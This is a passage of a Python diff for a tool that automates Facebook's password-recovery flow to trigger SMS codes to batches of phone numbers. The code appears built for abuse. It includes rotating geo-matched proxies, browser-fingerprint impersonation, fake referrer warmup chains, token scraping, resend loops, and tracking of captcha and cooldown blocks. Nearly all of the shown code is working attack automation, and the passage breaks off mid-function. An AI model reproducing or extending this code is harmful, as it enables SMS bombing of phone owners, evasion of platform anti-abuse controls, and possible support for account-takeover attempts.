+    "retries": 2,
+    "sms_only": True,
+}
+
+def load_cfg():
+    d = dict(DEFAULTS)
+    try:
+        with open(CONFIG_FILE) as f:
+            d.update(json.load(f))
+    except Exception:
+        pass
+    if d.get("engine") not in CHANNELS:
+        d["engine"] = "sms"
+    return d
+
+def save_cfg(c):
+    try:
+        with open(CONFIG_FILE, "w") as f:
+            json.dump(c, f, indent=2)
+        _chmod600(CONFIG_FILE)
+    except Exception:
+        pass
+
+# ─────────────────────────── state ───────────────────────────
+lock = threading.Lock()
+proxy_lock = threading.Lock()
+proxy_list, proxy_idx = [], 0
+proxy_busy = set()
+proxy_geo = {}
+proxy_fails = {}
+proxy_dead = set()
+stats = {"total": 0, "done": 0, "sent": 0, "unver": 0, "noacc": 0, "nosms": 0,
+         "cap": 0, "geo": 0, "pxy": 0, "fail": 0, "err": 0}
+batch_total = 0
+
+def mark_dead(p):
+    if p:
+        with proxy_lock:
+            proxy_dead.add(p)
+
+def mark_fail(p):
+    if not p:
+        return
+    with proxy_lock:
+        proxy_fails[p] = proxy_fails.get(p, 0) + 1
+        if proxy_fails[p] >= 2:
+            proxy_dead.add(p)
+
+def set_geo(p, iso):
+    if p and iso:
+        with proxy_lock:
+            proxy_geo[p] = iso
+            proxy_fails[p] = 0
+
+def next_proxy(cfg, want_iso=""):
+    global proxy_idx
+    if cfg["proxy_mode"] == "single":
+        return parse_proxy(cfg["proxy_single"]) or None
+    if cfg["proxy_mode"] != "file" or not proxy_list:
+        return None
+    with proxy_lock:
+        alive = [p for p in proxy_list if p not in proxy_dead]
+        if not alive:
+            return None
+        pool = alive
+        if want_iso:
+            match = [p for p in pool if proxy_geo.get(p) and geo_ok(proxy_geo[p], want_iso)]
+            if match:
+                pool = match
+        for _ in range(len(pool)):
+            p = pool[proxy_idx % len(pool)]
+            proxy_idx += 1
+            if p not in proxy_busy:
+                proxy_busy.add(p)
+                return p
+        p = pool[proxy_idx % len(pool)]
+        proxy_idx += 1
+        return p
+
+def release_proxy(p):
+    if p:
+        with proxy_lock:
+            proxy_busy.discard(p)
+
+def bump(k):
+    with lock:
+        stats[k] = stats.get(k, 0) + 1
+
+def pick_lang(cfg, cc, ip_cc=None):
+    mode = cfg["lang_mode"]
+    if mode == "fixed":
+        f = (cfg["lang_fixed"] or "en-US").strip()
+        return f + ",en;q=0.8", f.replace("-", "_")
+    if mode == "rotate":
+        return lang_for(random.choice(list(LANG_MAP.keys())))
+    if ip_cc:
+        for k, iso in ISO_OF.items():
+            if iso == ip_cc:
+                return lang_for(k)
+    return lang_for(cc)
+
+def gen_s():
+    return ":".join("".join(random.choices(string.ascii_lowercase + string.digits, k=6))
+                    for _ in range(3))
+
+def jazoest(t):
+    return ("2" + "".join(str(ord(c)) for c in t)) if t else ""
+
+def b36(n):
+    if n == 0:
+        return "0"
+    ch = "0123456789abcdefghijklmnopqrstuvwxyz"
+    o = ""
+    while n > 0:
+        n, r = divmod(n, 36)
+        o = ch[r] + o
+    return o
+
+def cc_of(num):
+    d = re.sub(r"\D", "", num or "")
+    for cc in KNOWN_CC:
+        if d.startswith(cc):
+            return cc
+    return "1"
+
+def normalize_num(raw, cfg):
+    s = (raw or "").strip()
+    d = re.sub(r"\D", "", s)
+    if not d:
+        return ""
+    cc = re.sub(r"\D", "", str(cfg.get("default_cc") or "880")) or "880"
+
+    explicit = s.startswith("+") or d.startswith("00")
+    if d.startswith("00"):
+        d = d[2:]
+    local = d.startswith("0")
+    d = d.lstrip("0")
+    if not d:
+        return ""
+
+    while d.startswith(cc + cc):
+        d = d[len(cc):]
+
+    m = next((k for k in KNOWN_CC if d.startswith(k)), "")
+    intl = bool(m) and (len(d) - len(m)) >= 7
+    if m == "1" and cc != "1" and len(d) <= 10:
+        intl = False
+    if local or explicit:
+        intl = bool(m) and d.startswith(cc)
+    if not intl and not d.startswith(cc):
+        d = cc + d
+    while d.startswith(cc + cc):
+        d = d[len(cc):]
+    return "+" + d
+
+# ─────────────────────────── masked-number verify ───────────────────────────
+def tail_of(num, n=4):
+    d = re.sub(r"\D", "", num or "")
+    return d[-n:] if len(d) >= n else d
+
+MASK_RE = re.compile(r"(?:[•*·xX●]{2,}[\s\-]*)+(\d{2,4})")
+
+def masked_tail_match(text, num, n=4):
+    tail = tail_of(num, n)
+    if not tail or not text:
+        return False
+    for m in MASK_RE.finditer(text):
+        if m.group(1).endswith(tail[-2:]) or m.group(1) == tail:
+            return True
+    if re.search(r"[•*·xX●][\s\d•*·xX●\-]*" + re.escape(tail), text):
+        return True
+    return False
+
+def phone_indices(blob, num):
+    tail = tail_of(num, 4)
+    out = []
+    for i, m in enumerate(MASK_RE.finditer(blob or "")):
+        if m.group(1).endswith(tail[-2:]) or m.group(1) == tail:
+            out.append(i)
+    return out
+
+# ─────────────────────────── proxy scan ───────────────────────────
+def probe_proxy(p):
+    try:
+        r = plain_requests.get("https://ipinfo.io/json",
+                               proxies={"http": p, "https": p},
+                               timeout=9, verify=False)
+        j = r.json()
+        iso = (j.get("country") or "").upper()
+        if iso:
+            set_geo(p, iso)
+        else:
+            mark_dead(p)
+    except Exception:
+        mark_dead(p)
+
+def prescan_proxies(limit=300, workers=14):
+    pl = list(proxy_list)[:limit]
+    if not pl:
+        return 0, 0
+    spin_start("scanning proxies")
+    with ThreadPoolExecutor(max_workers=workers) as ex:
+        list(ex.map(probe_proxy, pl))
+    spin_stop()
+    alive = len([p for p in pl if p not in proxy_dead])
+    return alive, len(pl) - alive
+
+def count_alive():
+    return len([p for p in proxy_list if p not in proxy_dead])
+
+# ─────────────────────────── session ───────────────────────────
+def new_session(cfg, proxy, prof, lang):
+    s = None
+    tg = _imp_targets(prof["imp"])
+    random.shuffle(tg)
+    for imp in tg:
+        try:
+            s = cffi_requests.Session(impersonate=imp)
+            break
+        except Exception:
+            continue
+    if s is None:
+        s = plain_requests.Session()
+    try:
+        s.verify = False
+    except Exception:
+        pass
+    h = {
+        "user-agent": random.choice(prof["uas"]) if cfg.get("rotate_ua") else prof["uas"][0],
+        "accept-language": lang,
+        "accept": "text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8",
+        "sec-fetch-site": "none",
+        "sec-fetch-mode": "navigate",
+        "sec-fetch-dest": "document",
+        "sec-fetch-user": "?1",
+        "upgrade-insecure-requests": "1",
+    }
+    if prof.get("ch_ua"):
+        h["sec-ch-ua"] = prof["ch_ua"]
+        h["sec-ch-ua-mobile"] = "?1" if prof.get("mobile") else "?0"
+        h["sec-ch-ua-platform"] = '"%s"' % prof.get("platform", "Android")
+    s.headers.update(h)
+    if proxy:
+        s.proxies = {"http": proxy, "https": proxy}
+    return s
+
+def warmup(s, cfg, lang, chain):
+    prev = ""
+    for url in chain[:-1]:
+        try:
+            s.get(url, timeout=cfg["timeout"], allow_redirects=True,
+                  headers={"accept-language": lang,
+                           "referer": prev or "https://www.google.com/",
+                           "sec-fetch-site": "cross-site" if prev else "none"})
+            time.sleep(random.uniform(0.6, 1.9))
+        except Exception as e:
+            if is_proxy_err(str(e)):
+                raise
+        prev = url
+    return prev or chain[-1]
+
+def geo_probe(s, cfg, lang):
+    for url in ("https://ipinfo.io/json", "https://ip-api.com/json"):
+        try:
+            r = s.get(url, timeout=8,
+                      headers={"accept": "application/json", "accept-language": lang})
+            j = r.json()
+            cc = (j.get("country") or j.get("countryCode") or "")
+            if isinstance(cc, str) and len(cc) == 2:
+                return cc.upper()
+        except Exception as e:
+            if is_proxy_err(str(e)):
+                raise
+            continue
+    return ""
+
+def geo_gate(cfg, ip_cc, num_iso):
+    if not ip_cc or not num_iso or geo_ok(ip_cc, num_iso):
+        return None
+    if cfg.get("strict_geo"):
+        return "GEO"
+    return "ip %s vs num %s" % (ip_cc, num_iso)
+
+# ─────────────────────────── token helpers ───────────────────────────
+def _ex(pats, text, dft=""):
+    for p in pats:
+        m = re.search(p, text or "")
+        if m:
+            for g in m.groups():
+                if g:
+                    return g
+    return dft
+
+def grab_tokens(html, jar):
+    lsd = _ex([r'"LSD",\[\],\{"token":"([^"]+)"\}', r'"lsd":"([^"]+)"',
+               r'name="lsd" value="([^"]+)"'], html)
+    dtsg = _ex([r'name="fb_dtsg" value="([^"]+)"',
+                r'"DTSGInitialData",\[\],\{"token":"([^"]+)"\}'], html)
+    rev = _ex([r'"server_revision":(\d+)'], html, "1052986228")
+    hsi = _ex([r'"hsi":"(\d+)"'], html, "7707864257778152385")
+    hs = _ex([r'"haste_session":"([^"]+)"'], html,
+             "20758.HYP:wbloks_caa_pkg.2.1...0")
+    bkv = _ex([r'versioning_id:"([a-f0-9]{64})"',
+               r'"__bkv"\s*:\s*"([a-f0-9]{40,})"'], html,
+              "3c2a1fb8e5d0947ace12b3f6741092853de814cd35e59546e9a48dadc54952c")
+    cds = re.findall(r"[\w\-]{50,}\|arm", html or "")
+    dyn = _ex([r'"__dyn"\s*:\s*"([^"]+)"'], html, "")
+    if not lsd or not cds:
+        return None
+    return {"lsd": lsd, "dtsg": dtsg, "rev": rev, "hsi": hsi, "hs": hs,
+            "bkv": bkv, "cd": cds[0], "dyn": dyn, "datr": (jar or {}).get("datr", "")}
+
+def common(hs, rev, s, hsi, dyn, lsd, jz, comet="33"):
+    return {"__user": "0", "__a": "1", "__hs": hs, "dpr": "3",
+            "__ccg": "EXCELLENT", "__rev": rev, "__s": s, "__hsi": hsi,
+            "__dyn": dyn or "7xeUmwlE6XwkEiB4K7oFomgwTxB35oz8h2pxi4Eywdo5u4o1mxy7m1uxuCFQ84K",
+            "__comet_req": comet, "__spin_r": rev, "__spin_b": "trill",
+            "__spin_t": str(int(time.time())), "__jssesw": "1",
+            "fb_dtsg": "", "jazoest": jz, "lsd": lsd}
+
+def search_params(q, cd, wf, tid="jlzd35:93"):
+    return json.dumps({
+        "server_params": {
+            "event_request_id": str(uuid.uuid4()),
+            "INTERNAL__latency_qpl_marker_id": 36707139,
+            "INTERNAL__latency_qpl_instance_id": int(time.time() * 100000),
+            "device_id": None, "family_device_id": None, "waterfall_id": wf,
+            "offline_experiment_group": None, "layered_homepage_experiment_group": None,
+            "is_platform_login": 0, "is_from_logged_in_switcher": 0,
+            "is_from_logged_out": 0, "access_flow_version": "pre_mt_behavior",
+            "login_surface": "login_home", "login_entry_point": "logged_out",
+            "context_data": cd,
+        },
+        "client_input_params": {
+            "zero_balance_state": "", "search_query": q, "fetched_email_list": [],
+            "fetched_email_token_list": [], "sso_accounts_auth_data": [], "sfdid": "",
+            "text_input_id": tid, "encrypted_msisdn": "", "headers_infra_flow_id": "",
+            "was_headers_prefill_available": 0, "was_headers_prefill_used": 0,
+            "ig_oauth_token": [], "android_build_type": "", "is_whatsapp_installed": 0,
+            "device_network_info": "", "accounts_list": [], "is_oauth_without_permission": 0,
+            "search_screen_type": "mobile", "ig_vetted_device_nonce": "",
+            "gms_incoming_call_retriever_eligibility": "client_not_supported",
+            "auth_secure_device_id": "", "blocked_uids": [], "cloud_trust_token": None,
+            "network_bssid": None, "lois_settings": {"lois_token": ""}, "aac": "",
+        },
+    })
+
+MULTI_SIG = ("choose your account", "choose an account", "select your account",
+             "multiple accounts", "account_disambiguation",
+             "caa.ar.multiple_accounts", "caa.ar.account_selection")
+
+CODE_OK = ("initiate_view_code_send_success", "code_send_success", "CODE_ENTRY")
+
+def resend_loop_mobile(s, post_h, base, po, url_send, cfg):
+    note = []
+    for i in range(1, max(0, int(cfg["resend"])) + 1):
+        lo = float(cfg.get("resend_wait_min", 28))
+        hi = float(cfg.get("resend_wait_max", 48))
+        time.sleep(random.uniform(min(lo, hi), max(lo, hi)))
+        try:
+            rr = s.post(url_send, headers=post_h,
+                        data={**base, "__req": b36(30 + i), "params": po},
+                        timeout=cfg["timeout"])
+            if any(k in rr.text for k in CODE_OK):
+                note.append("r%d ok" % i)
+            else:
+                note.append("r%d skip" % i)
+        except Exception:
+            note.append("r%d err" % i)
+    return " ".join(note)
+
+# ─────────────────────────── MOBILE ENGINE (sms / lite / messenger) ───────────────────────────
+def engine_mobile(num, cfg, px, lite=False, route=None):
+    """route: None | 'lite' | 'messenger' — delivery is always SMS."""
+    clean = re.sub(r"\D", "", num)
+    cc = cc_of(clean)
+    num_iso = iso_of(cc)
+    prof, _ = pick_profile(cfg)
+    lang0, _loc0 = pick_lang(cfg, cc)
+    s = new_session(cfg, px, prof, lang0)
+    wf = str(uuid.uuid4())
+
+    try:
+        if lite:
+            chain = random.choice(CHAINS_LITE)
+        elif route == "messenger":
+            chain = random.choice(CHAINS_MSGR_M)
+        else:
+            chain = random.choice(CHAINS_M)
+
+        if lite:
+            try:
+                s.get(chain[0], timeout=cfg["timeout"], allow_redirects=True,
+                      headers={"accept-language": lang0, "referer": "https://www.google.com/"})
+            except Exception as e:
+                if is_proxy_err(str(e)):
+                    raise
+            ref = chain[0]
+        else:
+            ref = warmup(s, cfg, lang0, chain)
+
+        ip_cc = ""
+        if not lite:
+            ip_cc = geo_probe(s, cfg, lang0)
+            if ip_cc and px:
+                set_geo(px, ip_cc)
+            gate = geo_gate(cfg, ip_cc, num_iso)
+            if gate == "GEO":
+                return "GEO", "ip %s vs num %s" % (ip_cc, num_iso)
+            warn = gate or ""
+        else:
+            warn = ""
+
+        lang, fb_locale = pick_lang(cfg, cc, ip_cc or None)
+        s.cookies.set("locale", fb_locale, domain=".facebook.com")
+
+        ctx = "recover&ref=messenger" if route == "messenger" else "recover"
+        r = s.get("https://m.facebook.com/login/identify/?ctx=" + ctx + "&locale=" + fb_locale,
+                  timeout=cfg["timeout"], allow_redirects=True,
+                  headers={"referer": ref, "accept-language": lang,
+                           "sec-fetch-site": "same-origin"})
+        if r.status_code != 200:
+            return "ERR", "identify HTTP %s" % r.status_code
+        tk = grab_tokens(r.text, s.cookies.get_dict())
+        if not tk:
+            return "ERR", "no tokens (identify)"
+
+        post_h = {
+            "user-agent": s.headers.get("user-agent"),
+            "accept": "*/*",
+            "accept-language": lang,
+            "content-type": "application/x-www-form-urlencoded;charset=UTF-8",
+            "origin": "https://m.facebook.com",
+            "referer": "https://m.facebook.com/login/identify/?ctx=" + ctx + "&locale=" + fb_locale,
+            "sec-fetch-site": "same-origin",
+            "sec-fetch-mode": "cors",
+            "sec-fetch-dest": "empty",
+        }
+        base = common(tk["hs"], tk["rev"], gen_s(), tk["hsi"], tk["dyn"],
+                      tk["lsd"], jazoest(tk["dtsg"] or tk["lsd"]))
+        base["fb_dtsg"] = tk["dtsg"]
+
+        q = num if num.startswith("+") else "+" + clean
+        url_search = ("https://m.facebook.com/async/wbloks/fetch/?appid=com.bloks.www.caa.ar.search.async"
+                      "&type=action&__bkv=" + tk["bkv"])
+        r2 = s.post(url_search, headers=post_h,
+                    data={**base, "params": search_params(q, tk["cd"], wf)},
+                    timeout=cfg["timeout"])
+        t2 = r2.text
+        cds = re.findall(r"[\w\-]{50,}\|arm", t2)
+        if not cds:
+            r2 = s.post(url_search, headers=post_h,
+                        data={**base, "params": search_params(clean, tk["cd"], wf)},
+                        timeout=cfg["timeout"])
+            t2 = r2.text
+            cds = re.findall(r"[\w\-]{50,}\|arm", t2)
+
+        low = t2.lower()
+        dyn2 = re.search(r'"__dyn"\s*:\s*"([^"]+)"', t2)
+        if dyn2:
+            base["__dyn"] = dyn2.group(1)
+
+        if any(x in low for x in MULTI_SIG):
+            return "FAIL", "multiple accounts"
+        if not cds:
+            if "search_error_dialog_shown" in t2:
+                return "NOACC", "not found"
+            return "NOACC", "no account matched"
+
+        cd2 = cds[-1]
+        cur = cd2
+        t4 = t2
+
+        if "caa.ar.initiate_view" not in t2 and "caa.ar.auth_method" in t2:
+            scr = re.search(r'\\"BACK\\" \\"([a-z0-9]+:\d+)\\"', t2)
+            scr = scr.group(1) if scr else "jm52g2:3"
+            pa = json.dumps({"params": json.dumps({
+                "server_params": {
+                    "device_id": None, "waterfall_id": wf, "is_platform_login": 0,
+                    "is_from_logged_out": 0, "access_flow_version": "pre_mt_behavior",
+                    "login_surface": "account_recovery",
+                    "login_entry_point": "account_recovery",
+                    "back_nav_action": "BACK", "INTERNAL_INFRA_screen_id": scr,
+                    "context_data": cd2},
+                "client_input_params": {"lois_settings": {"lois_token": ""},
+                                        "zero_balance_state": "", "aac": ""}})})
+            r3 = s.post("https://m.facebook.com/async/wbloks/fetch/?appid=com.bloks.www.caa.ar.auth_method&type=app&__bkv=" + tk["bkv"],
+                        headers=post_h, data={**base, "__req": "b", "params": pa},
+                        timeout=cfg["timeout"])
+            t3 = r3.text
+            asyncp = ""
+            for cand in re.findall(r'\\"([A-Za-z0-9_\-]{80,})\\"', t3):
+                if "|arm" not in cand:
+                    asyncp = cand
+                    break
+            c3 = re.findall(r"[\w\-]{50,}\|arm", t3)
+            cd3 = c3[-1] if c3 else cd2
+            pr = json.dumps({"server_params": {
+                "device_id": None, "auth_method": "password",
+                "is_auth_method_rejected": 1, "auth_method_async_params": asyncp,
+                "INTERNAL__latency_qpl_marker_id": 36707139,
+                "INTERNAL__latency_qpl_instance_id": int(time.time() * 100000),
+                "family_device_id": None, "waterfall_id": wf,
+                "offline_experiment_group": None, "layered_homepage_experiment_group": None,
+                "is_platform_login": 0, "is_from_logged_in_switcher": 0,
+                "is_from_logged_out": 0, "access_flow_version": "pre_mt_behavior",
+                "login_surface": "account_recovery",
+                "login_entry_point": "account_recovery", "context_data": cd3},
+                "client_input_params": {"zero_balance_state": "", "android_build_type": "",
+                                        "cloud_trust_token": None, "network_bssid": None,
+                                        "lois_settings": {"lois_token": ""}, "aac": ""}})
+            r4 = s.post("https://m.facebook.com/async/wbloks/fetch/?appid=com.bloks.www.caa.ar.auth_method.async&type=action&__bkv=" + tk["bkv"],
+                        headers=post_h, data={**base, "__req": "g", "params": pr},
+                        timeout=cfg["timeout"])
+            t4 = r4.text
+            c4 = re.findall(r"[\w\-]{50,}\|arm", t4)
+            cur = c4[-1] if c4 else cd3
+
+        iscr = re.search(r'INTERNAL_INFRA_screen_id["\s:]+([a-z0-9]+:\d+)', t4)
+        iscr = iscr.group(1) if iscr else "jm929a:2"
+        pi = json.dumps({"params": json.dumps({
+            "server_params": {
+                "device_id": None, "waterfall_id": wf, "is_platform_login": 0,
+                "is_from_logged_out": 0, "access_flow_version": "pre_mt_behavior",
+                "login_surface": "account_recovery",
+                "login_entry_point": "account_recovery",
+                "back_nav_action": "BACK", "INTERNAL_INFRA_screen_id": iscr,
+                "context_data": cur},
+            "client_input_params": {"lois_settings": {"lois_token": ""},
+                                    "machine_id": "", "zero_balance_state": "",
+                                    "aac": ""}})})
+        r5 = s.post("https://m.facebook.com/async/wbloks/fetch/?appid=com.bloks.www.caa.ar.initiate_view&type=app&__bkv=" + tk["bkv"],
+                    headers=post_h, data={**base, "__req": "h", "params": pi},
+                    timeout=cfg["timeout"])
+        t5 = r5.text
+        if any(x in t5.lower() for x in MULTI_SIG):
+            return "FAIL", "multiple accounts"
+        if "phone" not in t5.lower() and "sms" not in t5.lower():
+            return "NOSMS", "no phone option"
+
+        m5 = re.search(r'\\"([A-Za-z0-9_\-]{100,}(?:\\\||\|)arm)\\" \([^\)]+\(dkc \\"is_loading\\"\) \(dkc \\"([^"\\]+)\\"\)', t5)
+        if m5:
+            cd5 = m5.group(1).replace("\\|", "|")
+            load = m5.group(2)
+        else:
+            a5 = re.findall(r"[\w\-]{50,}\|arm", t5)
+            cd5 = a5[-1] if a5 else cur
+            load = "2;1ki7cfc3a7;0"
+
+        url_send = ("https://m.facebook.com/async/wbloks/fetch/"
+                    "?appid=com.bloks.www.caa.ar.auth_option_selection.async&type=action&__bkv=" + tk["bkv"])
+
+        def make_po(opt, idx):
+            return json.dumps({"server_params": {
+                "device_id": None, "event_request_id": str(uuid.uuid4()),
+                "login_type": "FB_SSO",
+                "auth_options": ["phone", "whatsapp", "messenger", "password"],
+                "lara_usage": 0, "is_feta_auth_option": 0,
+                "INTERNAL__latency_qpl_marker_id": 36707139,
+                "INTERNAL__latency_qpl_instance_id": int(time.time() * 100000),
+                "family_device_id": None, "waterfall_id": wf,
+                "offline_experiment_group": None, "layered_homepage_experiment_group": None,
+                "is_platform_login": 0, "is_from_logged_in_switcher": 0,
+                "is_from_logged_out": 0, "access_flow_version": "pre_mt_behavior",
+                "login_surface": "account_recovery", "login_entry_point": "account_recovery",
+                "context_data": cd5, "serialized_states": {"is_loading": load}},
+                "client_input_params": {
+                    "family_device_id": "", "machine_id": "", "zero_balance_state": "",
+                    "auth_option": opt, "android_build_type": "",
+                    "selected_phone_number_index": idx,
+                    "selected_xapp_contactpoint_index": -1,
+                    "selected_encrypted_bloks_xapp_cp_lookup_data": "",
+                    "cloud_trust_token": None, "network_bssid": None,
+                    "lois_settings": {"lois_token": ""}, "aac": ""}})
+
+        # ── SMS ONLY ──
+        idxs = phone_indices(t5, num)
+        target_ok = bool(idxs)
+        plan = [("phone", i) for i in (idxs or [-1])]
+        if not cfg.get("sms_only", True):
+            plan += [("whatsapp", -1), ("messenger", -1)]
+
+        verified = None
+        fallback = None
+        last_t = ""
+        reqn = 110
+        for opt, idx in plan:
+            try:
+                t6 = s.post(url_send, headers=post_h,
+                            data={**base, "__req": b36(reqn), "params": make_po(opt, idx)},
+                            timeout=cfg["timeout"]).text
+            except Exception:
+                reqn += 1
+                continue
+            reqn += 1
+            last_t = t6
+            hit = any(k in t6 for k in CODE_OK)
+            if hit and (masked_tail_match(t6, num) or target_ok):
+                verified = (opt, idx)
+                break
+            if hit and fallback is None:
+                fallback = (opt, idx)
+            if lite:
+                break
+            time.sleep(random.uniform(0.4, 1.1))
+
+        pick = verified or fallback
+        if not pick:
+            if "sms_drop_toast_shown" in last_t:
+                return "CAP", "sms cooldown"
+            if "generic_error_dialog_shown" in last_t or "something went wrong" in last_t.lower():
+                return "FAIL", "sms rejected"
+            return "FAIL", "trigger failed"
+
+        opt, idx = pick
+        note = "sms" + (" verified" if verified else " unverified")
+        if warn:
+            note += " · " + warn
+        if cfg["resend"]:
+            note += " · " + resend_loop_mobile(s, post_h, base, make_po(opt, idx), url_send, cfg)
+        return ("SENT" if verified else "UNVER"), note
+    except Exception as e:
+        msg = "%s: %s" % (type(e).__name__, str(e)[:60])
+        return ("PXY" if is_proxy_err(msg) else "ERR"), msg
+    finally:
+        try:
+            s.close()
+        except Exception:
+            pass
+
+# ─────────────────────────── WEB ENGINE ───────────────────────────
+def _ci_from(url, html):
+    for src in (url, html):
+        m = re.search(r"[?&]ci=([A-Za-z0-9_\-%\.=]{6,})", src or "")
+        if m:
+            return unquote(m.group(1))
+    return ""
+
+def _bloks_cipher(s, cfg, num, lang, wf):
+    """Fallback search through the mobile bloks flow -> (cipher, initiate_view_text)."""
+    try:
+        r = s.get("https://m.facebook.com/login/identify/?ctx=recover",
+                  timeout=cfg["timeout"], allow_redirects=True,
+                  headers={"accept-language": lang, "referer": "https://m.facebook.com/"})
+        tk = grab_tokens(r.text, s.cookies.get_dict())
+        if not tk:
+            return "", ""
+        post_h = {
+            "user-agent": s.headers.get("user-agent"), "accept": "*/*",
+            "accept-language": lang,
+            "content-type": "application/x-www-form-urlencoded;charset=UTF-8",
+            "origin": "https://m.facebook.com",
+            "referer": "https://m.facebook.com/login/identify/?ctx=recover",
+            "sec-fetch-site": "same-origin", "sec-fetch-mode": "cors",
+            "sec-fetch-dest": "empty",
+        }
+        base = common(tk["hs"], tk["rev"], gen_s(), tk["hsi"], tk["dyn"],
+                      tk["lsd"], jazoest(tk["dtsg"] or tk["lsd"]))
+        base["fb_dtsg"] = tk["dtsg"]
+        url_search = ("https://m.facebook.com/async/wbloks/fetch/?appid=com.bloks.www.caa.ar.search.async"
+                      "&type=action&__bkv=" + tk["bkv"])
+        r2 = s.post(url_search, headers=post_h,
+                    data={**base, "params": search_params(num, tk["cd"], wf)},
+                    timeout=cfg["timeout"])
+        cds = re.findall(r"[\w\-]{50,}\|arm", r2.text)
+        if not cds:
+            return "", ""
+        cur = cds[-1]
+        iscr = re.search(r'INTERNAL_INFRA_screen_id["\s:]+([a-z0-9]+:\d+)', r2.text)
+        iscr = iscr.group(1) if iscr else "jm929a:2"
+        pi = json.dumps({"params": json.dumps({
+            "server_params": {
+                "device_id": None, "waterfall_id": wf, "is_platform_login": 0,
+                "is_from_logged_out": 0, "access_flow_version": "pre_mt_behavior",
+                "login_surface": "account_recovery",
+                "login_entry_point": "account_recovery",
+                "back_nav_action": "BACK", "INTERNAL_INFRA_screen_id": iscr,
+                "context_data": cur},
+            "client_input_params": {"lois_settings": {"lois_token": ""},
+                                    "machine_id": "", "zero_balance_state": "", "aac": ""}})})
+        r5 = s.post("https://m.facebook.com/async/wbloks/fetch/?appid=com.bloks.www.caa.ar.initiate_view&type=app&__bkv=" + tk["bkv"],
+                    headers=post_h, data={**base, "__req": "h", "params": pi},
+                    timeout=cfg["timeout"])
+        t5 = r5.text
+        m = re.search(r'cipher\\?"\s*:\s*\\?"([A-Za-z0-9_\-=%\.]{10,})', t5)
+        return (m.group(1) if m else ""), t5
+    except Exception:
+        return "", ""
+
+def engine_web(num, cfg, px, methods=None, host="www.facebook.com"):
+    clean = re.sub(r"\D", "", num)
+    cc = cc_of(clean)
+    num_iso = iso_of(cc)
+    prof, _ = pick_profile(cfg)
+    lang0, _loc0 = pick_lang(cfg, cc)
+    s = new_session(cfg, px, prof, lang0)
+    wf = str(uuid.uuid4())
+    # SMS only by default
+    methods = methods or (["send_sms:0"] if cfg.get("sms_only", True)
+                          else ["send_sms:0", "send_whatsapp", "send_messenger"])
+
+    try:
+        ref = warmup(s, cfg, lang0, random.choice(CHAINS_W))
+
+        ip_cc = geo_probe(s, cfg, lang0)
+        if ip_cc and px:
+            set_geo(px, ip_cc)
+        gate = geo_gate(cfg, ip_cc, num_iso)
+        if gate == "GEO":
+            return "GEO", "ip %s vs num %s" % (ip_cc, num_iso)
+        warn = gate or ""
+
+        lang, _loc = pick_lang(cfg, cc, ip_cc)
+
+        r0 = s.get("https://www.facebook.com/recover/initiate/?ars=facebook_login",
+                   timeout=cfg["timeout"], allow_redirects=False,
+                   headers={"referer": ref, "accept-language": lang,
+                            "sec-fetch-site": "same-origin"})
+        loc = r0.headers.get("location", "")
+        ci = _ci_from(loc, "")
+        if not loc:
+            loc = "https://www.facebook.com/login/identify/?ctx=recover"
+        elif loc.startswith("/"):
+            loc = "https://www.facebook.com" + loc
+
+        rp = s.get(loc, timeout=cfg["timeout"], allow_redirects=True,
+                   headers={"accept-language": lang, "referer": ref})
+        html = rp.text
+        if not ci:
+            ci = _ci_from(str(rp.url), html)
+
+        lsd = _ex([r'"LSD",\[\],\{"token":"([^"]+)"\}',
+                   r'name="lsd" value="([^"]+)"'], html)
+        if not lsd:
+            return "ERR", "no lsd (web)"
+        hsi = _ex([r'"hsi":"(\d+)"'], html, "7707976571227258113")
+        hs = _ex([r'"haste_session":"([^"]+)"'], html,
+                 "20771.HYP:comet_loggedout_pkg.2.1...0")
+        rev = _ex([r'"server_revision":(\d+)'], html, "1054623785")
+        dyn = ("7xe6E5q5U5ObwKBAg5S1Dxu13w8CewSwMwNw9G2S0im3y4o0B-q1ew6ywaq0B04o5-0Bo7O2l0Fwqo31w"
+               "9O0H8-U2zxe2GewbS361qw8Xwn82Lw6OyES1Tw8W0Lo6-0Co1kU1bo8Xw8S0QU3yw")
+
+        h = {
+            "host": host, "user-agent": s.headers.get("user-agent"),
+            "accept": "*/*", "accept-language": lang,
+            "content-type": "application/x-www-form-urlencoded",
+            "origin": "https://" + host, "referer": loc,
+            "x-fb-friendly-name": "CAAFBAccountSearchViewQuery",
+            "x-fb-lsd": lsd,
+            "sec-fetch-site": "same-origin", "sec-fetch-mode": "cors",
+            "sec-fetch-dest": "empty",
+        }
+        base = {"__a": "1", "__user": "0", "__comet_req": "15", "__hs": hs,
+                "__rev": rev, "__hsi": hsi, "__dyn": dyn, "__csr": "",
+                "__spin_r": rev, "__spin_b": "trill", "__spin_t": str(int(time.time())),
+                "jazoest": jazoest(lsd), "lsd": lsd,
+                "fb_api_caller_class": "RelayModern", "server_timestamps": "true"}
+
+        def gql(name, doc, variables):
+            d = dict(base)
+            d["fb_api_req_friendly_name"] = name
+            d["doc_id"] = doc
+            d["variables"] = json.dumps(variables)
+            h2 = dict(h)
+            h2["x-fb-friendly-name"] = name
+            r = s.post("https://" + host + "/api/graphql/", headers=h2,
+                       data=d, timeout=cfg["timeout"])
+            t = r.text
+            if "for (;;);" in t:
+                t = t.split("for (;;);", 1)[1]
+            return json.loads(t)
+
+        def search(cipher_text, query):
+            try:
+                j = gql("CAAFBAccountSearchViewQuery", "29078541985133425",
+                        {"params": {"cipher_text": cipher_text, "context": "recover",
+                                    "event_request_id": str(uuid.uuid4()), "friend_name": "",
+                                    "search_query": query, "waterfall_id": wf}})
+            except Exception:
+                return None, True
+            bad = bool(j.get("errors"))
+            res = (j.get("data") or {}).get("caa_ar_fb_account_search") or {}
+            return res, bad
+
+        res, hard = {}, 0
+        seen = set()
+        for ct in (ci,):
+            if ct and ct not in seen:
+                seen.add(ct)
+                for qv in (num, "+" + clean):
+                    res, bad = search(ct, qv)
+                    hard += 1 if bad else 0
+                    res = res or {}
+                    if res.get("accounts") or res.get("redirect_uri"):
+                        break
+            if res.get("accounts") or res.get("redirect_uri"):
+                break
+
+        if not (res.get("accounts") or res.get("redirect_uri")):
+            try:
+                rr = s.get("https://www.facebook.com/login/identify/?ctx=recover&ars=facebook_login",
+                           timeout=cfg["timeout"], allow_redirects=True,
+                           headers={"accept-language": lang, "referer": loc})
+                fresh = _ci_from(str(rr.url), rr.text)
+            except Exception:
+                fresh = ""
+            if fresh and fresh not in seen:
+                seen.add(fresh)
+                res, bad = search(fresh, num)
+                hard += 1 if bad else 0
+                res = res or {}
+
